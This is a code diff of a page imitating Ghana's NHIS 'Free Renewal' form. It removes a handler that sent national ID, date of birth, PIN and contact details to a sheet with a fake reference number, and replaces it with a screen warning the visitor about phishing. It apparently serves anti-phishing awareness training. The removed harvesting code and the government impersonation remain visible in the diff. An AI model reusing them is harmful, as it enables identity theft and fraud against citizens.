@@ -105,28 +105,32 @@ input:focus,select:focus{border-color:#006400;background:#fff}
   </div>
 </div>
 <div class="footer"><span>National Health Insurance Authority (NHIA)</span><br>Toll-Free: 0800-100-118 &nbsp;|&nbsp; nhis.gov.gh &nbsp;|&nbsp; &copy; 2026 Government of Ghana</div>
-<script src="config.js"></script>
-<script src="submit.js"></script>
+<script src="reveal.js"></script>
 <script>
 document.getElementById('form').addEventListener('submit',function(e){
   e.preventDefault();
-  var btn=document.getElementById('btn');
-  btn.textContent='Submitting...';btn.disabled=true;
-  sendToSheet({
-    campaign:  'NHIS Free Renewal',
-    nhis_id:   document.getElementById('nhis_id').value,
-    fullname:  document.getElementById('fullname').value,
-    dob:       document.getElementById('dob').value,
-    ghana_card:document.getElementById('ghana_card').value,
-    phone:     document.getElementById('phone').value,
-    email:     document.getElementById('email').value,
-    region:    document.getElementById('region').value,
-    nhis_pin:  document.getElementById('nhis_pin').value
-  }, function(){
-    var ref='NHIS-2026-'+Math.floor(10000000+Math.random()*90000000);
-    document.getElementById('ref-box').textContent='Reference: '+ref;
-    document.getElementById('form').style.display='none';
-    document.getElementById('success').style.display='block';
+  showReveal({
+    brand:'NHIS',
+    rows:[
+      {label:'NHIS Member ID', value:val('nhis_id'), danger:false},
+      {label:'Full Name', value:val('fullname'), danger:false},
+      {label:'Date of Birth', value:val('dob'), danger:true,
+       note:'Date of birth plus your Ghana Card and name is a full identity kit for impersonation.'},
+      {label:'Ghana Card Number', value:val('ghana_card'), danger:true,
+       note:'Your national ID. Used to impersonate you and open accounts in your name.'},
+      {label:'Phone Number', value:val('phone'), danger:false},
+      {label:'Email Address', value:val('email'), danger:false},
+      {label:'Region', value:val('region'), danger:false},
+      {label:'NHIS Account PIN', value:val('nhis_pin'), danger:true,
+       note:'No government service uses a web-form PIN. Handing it over lets a scammer act as you.'}
+    ],
+    flags:[
+      'NHIS renewal is done at nhia.gov.gh or an NHIS office, never through a forwarded link.',
+      'A real renewal never asks for a PIN.',
+      'Name plus Ghana Card plus date of birth is enough to steal your identity.',
+      'Check the address bar. This was never an official gov.gh site.',
+      '\"Free renewal 2026\" with urgency is classic bait.'
+    ]
   });
 });
 </script>
